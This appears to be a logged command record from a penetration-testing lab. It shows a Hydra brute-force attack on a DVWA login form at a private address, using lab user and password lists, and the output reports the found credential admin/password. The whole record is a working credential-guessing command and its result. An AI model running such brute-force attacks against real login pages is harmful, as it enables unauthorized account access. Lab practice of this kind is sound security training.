@@ -1,0 +1,13 @@
+=== CMD_ID: 008 ===
+=== COMMAND ===
+timeout 60 hydra -L ~/lab/users.txt -P ~/lab/passwords.txt 192.168.60.20 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed" -t 4
+=== OUTPUT ===
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-26 03:01:12
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 70 login tries (l:7/p:10), ~18 tries per task
+[DATA] attacking http-post-form://192.168.60.20:80/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed
+[80][http-post-form] host: 192.168.60.20   misc: /dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed   login: admin   password: password
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-26 03:01:19
+=== EXIT_CODE: 0 ===
